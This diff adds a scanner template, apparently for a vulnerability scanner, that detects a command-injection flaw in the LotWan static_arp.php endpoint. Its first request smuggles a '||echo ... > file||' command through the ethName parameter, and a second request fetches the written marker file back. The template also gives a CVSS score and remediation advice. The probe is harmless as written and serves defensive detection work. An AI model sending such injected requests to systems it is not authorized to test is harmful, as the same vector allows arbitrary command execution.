@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-lotwan-staticarp-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/acc/bindipmac/static_arp.php?ethName=||echo%20ts7f3a9c2e8b1d4p6>tsconv9c2e8b.txt||"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "ethName 参数 || 拼接执行 echo，将标记写入 Web 目录"
+    ExecuteCondition: ""
+  - Method: GET
+    Url: "/acc/bindipmac/tsconv9c2e8b.txt"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取标记文件验证命令执行"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: LotWan广域网优化
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 华夏创新 LotWan static_arp.php 远程命令执行漏洞
+    Description: |
+      华夏创新 LotWan 广域网优化系统 /acc/bindipmac/static_arp.php 的 ethName 参数以 || 拼接进 shell 命令。
+      判定依据：探测版只执行 echo 写入固定标记文件并回取验证，两步命中才判定，命令只读不破坏系统。
+      已知边界：Web 目录权限异常时第二步不命中。
+    Solution: |
+      对 ethName 参数做严格过滤；限制 static_arp.php 的外部访问。
+  en:
+    Name: Linksolution LotWan static_arp.php RCE
+    Description: |
+      The ethName parameter of static_arp.php is concatenated into shell commands via ||. Detection: the probe only echoes a marker into a text file and fetches it back; both steps must hit.
+      Known limits: no hit if the web dir is not writable.
+    Solution: |
+      Sanitize the ethName parameter; restrict access to static_arp.php.
